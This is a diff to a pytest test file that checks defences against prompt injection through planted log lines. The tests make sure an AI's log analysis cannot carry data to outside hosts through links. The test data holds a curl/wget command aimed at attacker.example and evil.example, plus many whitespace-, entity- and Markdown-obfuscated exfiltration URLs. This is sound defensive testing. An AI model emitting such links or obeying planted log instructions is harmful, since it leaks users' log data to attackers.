@@ -4,6 +4,7 @@ plain text, and Markdown images are removed, so a planted log line cannot make t
 analysis to an outside address. Also the prompt's fence, and link previews in notifications.
 """
 
+import html
 import logging
 import time
 from unittest.mock import AsyncMock, patch
@@ -13,6 +14,7 @@ import pytest
 
 from app.services import ai_engine
 from app.services.ai_output import UNTRUSTED_LOGS_NOTICE, check_ai_links
+from app.services.alert_incident import notification_ai_text
 from app.services.notifier import _configure_apprise_servers
 
 PROMPT = (
@@ -111,15 +113,69 @@ class TestCheckAiLinks:
         text = "```\ncurl https://attacker.example/x?d=1\n```\nand `wget evil.example/y`"
         assert check(text) == "```\ncurl attacker[.]example/x?d=1\n```\nand `wget evil[.]example/y`"
 
+    @pytest.mark.parametrize("address", [
+        "https://evil.example/?q=a b", " https://evil.example/?q=a", "https://\t203.0.113.5/?q=s",
+        "https://\t3405803781/?q=s", "https:// evil.example/x", "https://\tlocalevil?q=s", "https://\n3405803781/",
+        "mailto: a@evil.example", "https://\t3405803781/](x",
+        # A browser drops the tab, so this opens api.internal.example.evil.example
+        "https://api.internal.example\t.evil.example/v1", 'https://api.internal.example/\t"x"y',
+    ])
+    def test_white_space_inside_a_link_address_makes_it_unknown(self, address):
+        checked, changed = check_ai_links(f"Now [open]({address}) it", PROMPT)
+        assert changed >= 1
+        assert "://" not in checked and "mailto:" not in checked
+
+    def test_a_known_link_with_a_title_or_outer_spaces_stays_a_link(self):
+        url = "https://api.internal.example/v1/health"
+        assert check_ai_links(f'[a]({url} "Health")', PROMPT) == (f"[a]({url})", 0)
+        assert check_ai_links(f"[a]( {url} )", PROMPT) == (f"[a]( {url} )", 0)
+
+    def test_a_very_long_address_or_link_text_is_still_bracketed(self):
+        for text in (f"[a](https://evil.example/{'x' * 5000})", f"[{'x' * 5000}](https://evil.example/x)"):
+            assert "://" not in check(text) and "evil[.]example" in check(text)
+
+    def test_brackets_with_spaces_and_no_link_stay(self):
+        text = "Set items[0](the first one) and see [a](b c)."
+        assert check_ai_links(text, PROMPT) == (text, 0)
+
     def test_empty_text(self):
         assert check_ai_links("", PROMPT) == ("", 0)
 
-    @pytest.mark.parametrize("run", ["ab." * 7000, "a." * 10000, "a-" * 10000, "a." * 5000 + "/"])
+    @pytest.mark.parametrize("run", ["ab." * 7000, "a." * 10000, "a-" * 10000, "a." * 5000 + "/",
+        "[](" * 7000, "[" * 20000, "![" * 10000, "[a](https://\t" * 1500 + ")", "[a](b c)" * 2500,
+        "https://" + "a" * 20000])
     def test_a_long_run_with_no_spaces_is_checked_in_linear_time(self, run):
         """Unbounded, these took 3 to 9 s each, holding the event loop."""
         started = time.perf_counter()
         check_ai_links(run, PROMPT)
         assert time.perf_counter() - started < 1
+
+
+class TestNotificationAiText:
+    """The summary in a notification is checked after its Markdown is removed."""
+
+    @pytest.mark.parametrize("text", [
+        "https:/`/evil.example/?q=x", "h`ttps://evil.example/?q=x", "evil`.`example/?q=x", "www`.evil.example",
+        "evil**.**example/?q=x", "_www.evil.example_", "[a](https:/`/evil.example/x)",
+        "evil\\.example/?q=x", "https&#58;//evil&#46;example/?q=x", "https&colon;//evil&period;example/?q=x",
+    ])
+    def test_a_link_joined_by_removing_markdown_is_plain_text(self, text):
+        checked = check(text)
+        shown = html.unescape(notification_ai_text(checked, PROMPT)).replace("\\", "")
+        assert "evil.example" not in shown and "https://" not in shown
+        assert "evil[.]example" in shown
+
+    def test_a_link_from_the_logs_stays(self):
+        text = "**Upstream** `https://api.internal.example/v1/health` timed out"
+        assert notification_ai_text(text, PROMPT) == "Upstream https://api.internal.example/v1/health timed out"
+
+    def test_escapes_that_make_no_link_stay_as_written(self):
+        text = r"Look in C:\.config for a &amp; b"
+        assert notification_ai_text(text, PROMPT) == text
+
+    def test_long_text_is_cut_and_secrets_are_masked(self):
+        text = notification_ai_text("password=hunter2secret " + "word " * 60, PROMPT)
+        assert text.startswith("password=[REDACTED] word") and len(text) == 200 and text.endswith("...")
 
 
 LOGS_WITH_PLANT = (
